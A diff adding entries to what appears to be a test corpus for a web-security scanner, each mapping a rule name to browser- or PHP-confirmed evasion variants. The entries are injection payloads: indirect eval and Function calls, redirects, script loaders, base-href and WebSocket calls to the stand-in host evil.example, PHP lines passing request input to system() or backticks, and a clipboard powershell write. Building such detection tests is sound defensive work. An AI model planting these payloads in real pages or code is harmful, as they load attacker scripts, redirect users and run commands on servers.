@@ -1363,5 +1363,399 @@
    "Firefox",
    "WebKit"
   ]
+ },
+ {
+  "id": "timer-bracket",
+  "rule": "pressfence-string-timer",
+  "text": "<script>window['setTimeout']('__hit();')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "timer-optional",
+  "rule": "pressfence-string-timer",
+  "text": "<script>setTimeout?.('__hit();')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-bracket",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>window['eval']('__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-indirect",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>(0,eval)('__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-optional",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>eval?.('__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-callback",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>Promise.resolve('__hit()').then(eval)</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "write-bracket",
+  "rule": "kvnbbg-document-write",
+  "text": "<script>document['write']('<b>')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "writeln",
+  "rule": "kvnbbg-document-write",
+  "text": "<script>document.writeln('<b>')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "function-call",
+  "rule": "pressfence-new-function",
+  "text": "<script>Function('__hit()')()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "function-bracket",
+  "rule": "pressfence-new-function",
+  "text": "<script>new window['Function']('__hit()')()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ctor-dot",
+  "rule": "pressfence-constructor-call",
+  "text": "<script>[].filter.constructor('__hit()')()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ctor-arrow",
+  "rule": "pressfence-constructor-call",
+  "text": "<script>(()=>{}).constructor('__hit()')()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "redirect-bracket",
+  "rule": "pressfence-redirect",
+  "text": "<script>location['href']='https://evil.example/'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "redirect-replace-bracket",
+  "rule": "pressfence-redirect",
+  "text": "<script>location['replace']('https://evil.example/')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "redirect-open-self",
+  "rule": "pressfence-redirect",
+  "text": "<script>window.open('https://evil.example/','_self')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "redirect-object-assign",
+  "rule": "pressfence-redirect",
+  "text": "<script>Object.assign(location,{href:'https://evil.example/'})</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "loader-getscript",
+  "rule": "pressfence-script-loader",
+  "text": "<script>jQuery.getScript('https://evil.example/x.js')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "loader-getscript-dollar",
+  "rule": "pressfence-script-loader",
+  "text": "<script>jQuery(function($){ $.getScript('https://evil.example/x.js') })</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "loader-assign",
+  "rule": "pressfence-script-loader",
+  "text": "<script>document.head.append(Object.assign(document.createElement('script'),{src:'https://evil.example/x.js'}))</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "object-html",
+  "rule": "pressfence-untrusted-object",
+  "text": "<object data=\"https://evil.example/x.html\" type=\"text/html\"></object>",
+  "confirmed_in": [
+   "Chromium",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "embed-html",
+  "rule": "pressfence-untrusted-object",
+  "text": "<embed src=\"https://evil.example/x.html\" type=\"text/html\">",
+  "confirmed_in": [
+   "Chromium",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "base-href",
+  "rule": "pressfence-base-address",
+  "text": "<base href=\"https://evil.example/\"><script src=\"x.js\"></script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "websocket-bracket",
+  "rule": "pressfence-websocket",
+  "text": "<script>new window['WebSocket']('wss://evil.example/')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "clipboard-bracket",
+  "rule": "pressfence-clipboard-command",
+  "text": "<script>navigator['clipboard'].writeText('powershell -c a')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "php-backtick",
+  "rule": "pressfence-request-input-call",
+  "text": "$o = `$_GET[c]`;",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-callable-string",
+  "rule": "pressfence-request-input-call",
+  "text": "array_map('system', [$_GET['c']]);",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "eval-parenthesized",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>(eval)('__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-call",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>eval.call(null,'__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-kept",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>var f=eval;f('__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-array",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>[eval][0]('__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-timer-argument",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>setTimeout(eval,0,'__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-indirect-member",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>(0,window.eval)('__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "function-member",
+  "rule": "pressfence-new-function",
+  "text": "<script>window.Function('__hit()')()</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ctor-tagged-dot",
+  "rule": "pressfence-constructor-call",
+  "text": "<script>[].filter.constructor`__hit\\x28\\x29```</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "websocket-member",
+  "rule": "pressfence-websocket",
+  "text": "<script>new window.WebSocket('wss://evil.example/')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "redirect-open-top",
+  "rule": "pressfence-redirect",
+  "text": "<script>window.open('https://evil.example/','_top')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "redirect-assign-window",
+  "rule": "pressfence-redirect",
+  "text": "<script>Object.assign(window.location,{href:'https://evil.example/'})</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "redirect-optional",
+  "rule": "pressfence-redirect",
+  "text": "<script>location?.replace('https://evil.example/')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "timer-optional-bracket",
+  "rule": "pressfence-string-timer",
+  "text": "<script>window?.['setTimeout']?.('__hit();')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "eval-bracket-comment",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>window /* c */ [ \"eval\" ]('__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
  }
 ]
